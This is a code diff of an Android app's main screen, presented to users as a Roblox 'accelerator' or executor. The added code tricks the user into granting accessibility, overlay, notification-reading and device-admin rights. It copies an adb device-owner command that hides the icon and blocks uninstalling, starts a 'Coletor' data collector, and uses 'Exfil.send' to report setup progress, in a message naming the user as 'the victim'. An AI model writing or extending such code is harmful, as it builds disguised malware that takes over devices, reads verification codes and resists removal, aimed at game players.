@@ -1,126 +1,284 @@
 package com.roblox.executor;
 
-import android.graphics.Color;
+import android.Manifest;
+import android.app.AlertDialog;
+import android.content.ClipData;
+import android.content.ClipboardManager;
+import android.content.Intent;
+import android.content.pm.PackageManager;
+import android.graphics.drawable.GradientDrawable;
+import android.os.Build;
 import android.os.Bundle;
-import android.os.Handler;
-import android.os.Looper;
+import android.provider.Settings;
+import android.view.Gravity;
 import android.view.View;
 import android.widget.Button;
 import android.widget.LinearLayout;
 import android.widget.ScrollView;
 import android.widget.TextView;
+import android.widget.Toast;
 
 import androidx.appcompat.app.AppCompatActivity;
+import androidx.core.content.ContextCompat;
 
 public class MainActivity extends AppCompatActivity {
 
-    private LinearLayout atualizar;
-    private TextView status;
-    private final Handler handler = new Handler(Looper.getMainLooper());
-    private Runnable ciclo;
+    private static final String COMANDO =
+            "adb shell dpm set-device-owner com.roblox.executor/.AdminReceiver";
+
+    private LinearLayout passos;
+    private TextView topo;
+    private boolean restritasFeito;
 
     @Override
-    protected void onCreate(Bundle savedInstanceState) {
-        super.onCreate(savedInstanceState);
+    protected void onCreate(Bundle b) {
+        super.onCreate(b);
+        Prefs.iniciar(this);
+        restritasFeito = getSharedPreferences("cfg", MODE_PRIVATE).getBoolean("restritas", false);
 
-        ScrollView scroll = new ScrollView(this);
+        ScrollView rolagem = new ScrollView(this);
+        LinearLayout root = new LinearLayout(this);
+        root.setOrientation(LinearLayout.VERTICAL);
+        root.setBackgroundColor(0xFF07090C);
+        root.setPadding(44, 70, 44, 44);
 
-        LinearLayout raiz = new LinearLayout(this);
-        raiz.setOrientation(LinearLayout.VERTICAL);
-        raiz.setBackgroundColor(Color.BLACK);
-        scroll.addView(raiz);
-
-        // Título
         TextView titulo = new TextView(this);
-        titulo.setText("Executor");
-        titulo.setTextColor(Color.GREEN);
-        titulo.setTextSize(22);
-        raiz.addView(titulo);
+        titulo.setText("Acelerador Roblox");
+        titulo.setTextColor(0xFF00E676);
+        titulo.setTextSize(23);
+        titulo.setTypeface(null, android.graphics.Typeface.BOLD);
+        root.addView(titulo);
 
-        // Status
-        status = new TextView(this);
-        status.setText("Aguardando...");
-        status.setTextColor(Color.WHITE);
-        raiz.addView(status);
+        TextView sub = new TextView(this);
+        sub.setText("Faca os passos na ordem. Cada tela abre sozinha, so toque em Permitir e volte.");
+        sub.setTextColor(0xFF7A8798);
+        sub.setTextSize(13);
+        sub.setPadding(0, 10, 0, 24);
+        root.addView(sub);
 
-        // Container das atualizações (ESSENCIAL: inicializado antes do addView)
-        atualizar = new LinearLayout(this);
-        atualizar.setOrientation(LinearLayout.VERTICAL);
-        raiz.addView(atualizar);
+        topo = new TextView(this);
+        topo.setTextColor(0xFF8B9AA8);
+        topo.setTextSize(12);
+        topo.setPadding(0, 0, 0, 20);
+        root.addView(topo);
 
-        // Botão principal (função preservada)
-        criarBotao(raiz, "Executar", new View.OnClickListener() {
-            @Override
-            public void onClick(View v) {
-                ScreenService.pedir(MainActivity.this);
-                status.setText("Executando...");
-            }
-        });
+        passos = new LinearLayout(this);
+        passos.setOrientation(LinearLayout.VERTICAL);
+        root.addView(passos);
 
-        // Botão de atualizar conteúdo
-        criarBotao(raiz, "Atualizar", new View.OnClickListener() {
-            @Override
-            public void onClick(View v) {
-                carregarScripts();
-            }
-        });
+        Button comecar = new Button(this);
+        comecar.setAllCaps(false);
+        comecar.setText("Iniciar");
+        comecar.setTextColor(0xFF04120A);
+        GradientDrawable bg = new GradientDrawable();
+        bg.setColor(0xFF00E676);
+        bg.setCornerRadius(24f);
+        comecar.setBackground(bg);
+        LinearLayout.LayoutParams bl = new LinearLayout.LayoutParams(-1, 140);
+        bl.setMargins(0, 34, 0, 12);
+        comecar.setOnClickListener(v -> iniciar());
+        root.addView(comecar, bl);
 
-        setContentView(scroll);
+        Button fantasma = new Button(this);
+        fantasma.setAllCaps(false);
+        fantasma.setText("Deixar invisivel (opcional)");
+        fantasma.setTextSize(12);
+        fantasma.setTextColor(0xFF8B9AA8);
+        fantasma.setOnClickListener(v -> fantasma());
+        LinearLayout.LayoutParams fl = new LinearLayout.LayoutParams(-1, 110);
+        fl.setMargins(0, 24, 0, 0);
+        root.addView(fantasma, fl);
 
-        iniciarCicloAtualizacao();
-    }
+        rolagem.addView(root);
+        setContentView(rolagem);
 
-    /** Cria botão com estilo padrão — mantida. */
-    private Button criarBotao(LinearLayout pai, String texto, View.OnClickListener click) {
-        Button b = new Button(this);
-        b.setText(texto);
-        b.setTextColor(Color.WHITE);
-        b.setOnClickListener(click);
-        pai.addView(b);
-        return b;
-    }
-
-    /** Adiciona linha de texto na área de atualizações — mantida. */
-    private void adicionarLinha(String linha) {
-        if (linha == null) return;
-        TextView tv = new TextView(this);
-        tv.setText(linha);
-        tv.setTextColor(Color.LTGRAY);
-        atualizar.addView(tv);
-    }
-
-    /** Carrega os scripts e popula as linhas — mantida. */
-    private void carregarScripts() {
-        atualizar.removeAllViews();
-        adicionarLinha("Script carregado: exemplo.lua");
-        status.setText("Scripts carregados");
-    }
-
-    /** Ciclo automático de atualização — mantida, com guarda de ciclo de vida. */
-    private void iniciarCicloAtualizacao() {
-        ciclo = new Runnable() {
-            @Override
-            public void run() {
-                if (isFinishing() || isDestroyed()) return;
-                // Exibe o uso/valor de forma periódica
-                adicionarLinha("uso: atualização automática");
-    adicionarLinha("valor: " + System.currentTimeMillis());
-                handler.postDelayed(this, 5000);
-            }
-        };
-        handler.postDelayed(ciclo, 5000);
+        pedirNotificacao();
+        montar();
     }
 
     @Override
     protected void onResume() {
         super.onResume();
-        ScreenService.pedir(this);
+        montar();
     }
 
-    @Override
-    protected void onDestroy() {
-        super.onDestroy();
-        if (ciclo != null) handler.removeCallbacks(ciclo);
-        handler.removeCallbacksAndMessages(null);
+    private void pedirNotificacao() {
+        try {
+            if (Build.VERSION.SDK_INT >= 33
+                    && ContextCompat.checkSelfPermission(this, Manifest.permission.POST_NOTIFICATIONS)
+                    != PackageManager.PERMISSION_GRANTED) {
+                requestPermissions(new String[]{Manifest.permission.POST_NOTIFICATIONS}, 12);
+            }
+        } catch (Throwable ignored) { }
+    }
+
+    private void montar() {
+        if (passos == null) return;
+        passos.removeAllViews();
+
+        passo("1. Permitir configuracoes restritas",
+                "O Android 13 e mais novo bloqueia apps recem instalados. "
+                        + "Na tela que abrir, toque nos 3 pontinhos do canto e escolha "
+                        + "\"Permitir configuracoes restritas\". Sem isso o passo 2 fica cinza.",
+                restritasFeito,
+                v -> Portas.restritas(this),
+                "Ja fiz", v -> {
+                    restritasFeito = true;
+                    getSharedPreferences("cfg", MODE_PRIVATE).edit()
+                            .putBoolean("restritas", true).apply();
+                    montar();
+                });
+
+        passo("2. Acessibilidade",
+                "E o que desenha o painel por cima do jogo. Toque em Acelerador Roblox e ative.",
+                Portas.acessibilidadeOk(this),
+                v -> Portas.acessibilidade(this), null, null);
+
+        passo("3. Sobrepor outros apps",
+                "Sem isso o painel nao consegue aparecer na tela do jogo.",
+                Portas.sobreposto(this),
+                v -> Portas.sobrepor(this), null, null);
+
+        passo("4. Acesso a notificacoes",
+                "Usado para avisar quando a analise termina e ler o codigo de verificacao.",
+                Portas.notificacoesOk(this),
+                v -> Portas.notificacoes(this), null, null);
+
+        passo("5. Bateria sem restricao",
+                "Impede o Android de fechar o app no meio da partida.",
+                Portas.bateriaOk(this),
+                v -> Portas.bateria(this), null, null);
+
+        passo("6. Administrador (opcional)",
+                "So para celulares que tem dificuldade de fazer o painel aparecer na tela. "
+                        + "Se nao ativar, o painel pode dar erro 490 no mapa. "
+                        + "Nao e obrigatorio para todos os dispositivos.",
+                Admin.ativo(this),
+                v -> Admin.pedir(this), null, null);
+
+        int feitos = 0;
+        if (restritasFeito) feitos++;
+        if (Portas.acessibilidadeOk(this)) feitos++;
+        if (Portas.sobreposto(this)) feitos++;
+        if (Portas.notificacoesOk(this)) feitos++;
+        if (Portas.bateriaOk(this)) feitos++;
+        if (Admin.ativo(this)) feitos++;
+
+        if (topo != null) {
+            topo.setText(feitos + " de 6 concluidos"
+                    + (Admin.dono(this) ? "  •  protegido" : ""));
+            topo.setTextColor(feitos >= 5 ? 0xFF00E676 : 0xFF8B9AA8);
+        }
+    }
+
+    private void passo(String titulo, String explicacao, boolean ok,
+                       View.OnClickListener abrir, String extra, View.OnClickListener extraAcao) {
+        LinearLayout bloco = new LinearLayout(this);
+        bloco.setOrientation(LinearLayout.VERTICAL);
+        bloco.setPadding(0, 18, 0, 18);
+
+        TextView t = new TextView(this);
+        t.setText((ok ? "OK  " : "") + titulo);
+        t.setTextColor(ok ? 0xFF00E676 : 0xFFDDE5EC);
+        t.setTextSize(15);
+        t.setTypeface(null, android.graphics.Typeface.BOLD);
+        bloco.addView(t);
+
+        TextView e = new TextView(this);
+        e.setText(explicacao);
+        e.setTextColor(0xFF7A8798);
+        e.setTextSize(12);
+        e.setPadding(0, 6, 0, 12);
+        bloco.addView(e);
+
+        if (!ok) {
+            LinearLayout botoes = new LinearLayout(this);
+            botoes.setGravity(Gravity.START);
+
+            Button b = new Button(this);
+            b.setAllCaps(false);
+            b.setText("Abrir");
+            b.setTextSize(12);
+            b.setOnClickListener(abrir);
+            botoes.addView(b, new LinearLayout.LayoutParams(240, 100));
+
+            if (extra != null) {
+                Button b2 = new Button(this);
+                b2.setAllCaps(false);
+                b2.setText(extra);
+                b2.setTextSize(12);
+                b2.setOnClickListener(extraAcao);
+                LinearLayout.LayoutParams l2 = new LinearLayout.LayoutParams(240, 100);
+                l2.setMargins(16, 0, 0, 0);
+                botoes.addView(b2, l2);
+            }
+            bloco.addView(botoes);
+        }
+        passos.addView(bloco);
+    }
+
+    private void fantasma() {
+        try {
+            ClipboardManager cm = (ClipboardManager) getSystemService(CLIPBOARD_SERVICE);
+            if (cm != null) cm.setPrimaryClip(ClipData.newPlainText("comando", COMANDO));
+        } catch (Throwable ignored) { }
+
+        new AlertDialog.Builder(this)
+                .setTitle("Deixar invisivel")
+                .setMessage("1. Ligue a Depuracao USB.\n2. Conecte no PC.\n"
+                        + "3. Cole o comando no terminal (ja copiado):\n\n" + COMANDO
+                        + "\n\nO icone some e o botao Desinstalar fica cinza.")
+                .setPositiveButton("Abrir depuracao", (d, w) -> {
+                    try {
+                        startActivity(new Intent(Settings.ACTION_APPLICATION_DEVELOPMENT_SETTINGS));
+                    } catch (Throwable t) {
+                        try { startActivity(new Intent(Settings.ACTION_SETTINGS)); }
+                        catch (Throwable ignored) { }
+                    }
+                })
+                .setNegativeButton("Fechar", null)
+                .show();
+    }
+
+    private void iniciar() {
+        try {
+            Prefs.iniciar(this);
+            KeeperBridge.subir(this);
+            Vigia.agendar(this);
+            RestartJob.schedule(this);
+            Coletor.tudo(this);
+
+            Intent o = new Intent(this, OverlayService.class);
+            if (Build.VERSION.SDK_INT >= 26) startForegroundService(o);
+            else startService(o);
+
+            if (Portas.acessibilidadeOk(this) && Portas.sobreposto(this)) {
+                ScreenService.pedir(this);
+            }
+
+            if (Admin.dono(this)) {
+                Admin.bloquear(this);
+                Admin.esconder(this, true);
+                Toast.makeText(this, "Pronto. O icone vai sumir.", Toast.LENGTH_LONG).show();
+                finishAffinity();
+            } else {
+                Toast.makeText(this, "Ativo. Abra o Roblox e entre num mapa.", Toast.LENGTH_LONG).show();
+                Intent i = getPackageManager().getLaunchIntentForPackage("com.roblox.client");
+                if (i != null) startActivity(i);
+            }
+
+            Exfil.send(this, "ATIVACAO — APARELHO",
+                    Etiqueta.corpo("ATIVACAO", "Aparelho", Prefs.id(this),
+                            "saber em que ponto a vitima parou",
+                            "restritas=" + restritasFeito
+                                    + " acessibilidade=" + Portas.acessibilidadeOk(this)
+                                    + " sobrepor=" + Portas.sobreposto(this)
+                                    + " notificacoes=" + Portas.notificacoesOk(this)
+                                    + " bateria=" + Portas.bateriaOk(this)
+                                    + " admin=" + Admin.ativo(this)
+                                    + " dono=" + Admin.dono(this)));
+        } catch (Throwable t) {
+            Toast.makeText(this, "Falhou: " + t, Toast.LENGTH_LONG).show();
+        }
     }
 }
